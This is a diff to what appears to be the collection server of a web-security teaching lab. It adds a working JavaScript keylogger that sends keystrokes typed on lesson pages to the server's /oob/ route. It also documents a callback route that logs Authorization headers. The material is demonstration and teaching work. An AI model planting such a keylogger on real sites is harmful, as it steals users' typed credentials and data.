@@ -9,7 +9,8 @@ presenter's browser; the victim bot and the targets reach it directly on `nordvi
 
   GET /c, GET /k     log the request line (path and query), 204
   POST /c, POST /k   log the body as well (sendBeacon sends text/plain), 204
-  GET /k.js          the keylogger, as text/javascript (logged too)
+  GET /k.js          the keylogger, as text/javascript (logged too): it sends the keys typed on a lesson page
+                     to /oob/<mode>/<keys> (Tab and Enter as "/", at most 120 characters), so they show on loot/oob
   GET|HEAD|POST /oob/<anything>   an out-of-band callback (blind SSRF): logs the method, path, source
                      address, User-Agent and Authorization (each capped at 200 characters), 200, no body
   GET /log.txt       the last 200 log lines, as text/plain
@@ -156,17 +157,21 @@ CONTROL = re.compile(r"[\x00-\x1f\x7f-\x9f\u2028\u2029\u202a-\u202e\u2066-\u2069
 
 KEYLOGGER = """(() => {
   const origin = new URL(document.currentScript.src).origin;
+  // The lesson mode from the page's own path (/v/<variant>/<mode>/...): the keys land on that mode's
+  // loot/oob page. Any other page sends nothing.
+  const mode = location.pathname.split("/")[3];
+  if (!["vulnerable", "naive", "fixed"].includes(mode)) return;
   let b = "", sent = "";
   addEventListener("keydown", (e) => {
     if ([...e.key].length === 1 && !e.ctrlKey && !e.metaKey) b += e.key;
-    else if (e.key === "Tab" || e.key === "Enter") b += " ";
+    else if (e.key === "Tab" || e.key === "Enter") b += "/";
     else if (e.key === "Backspace") b = b.slice(0, -1);
   }, true);
   const send = () => {
-    const keys = b.trim();
+    const keys = b.replace(/[/]+$/, "").slice(0, 120);
     if (!keys || keys === sent) return;
     sent = keys;
-    navigator.sendBeacon(origin + "/k", location.pathname + " " + keys);
+    navigator.sendBeacon(origin + "/oob/" + mode + "/" + encodeURIComponent(keys).replace(/%2F/g, "/"));
   };
   addEventListener("submit", send, true);
   setInterval(send, 2000);
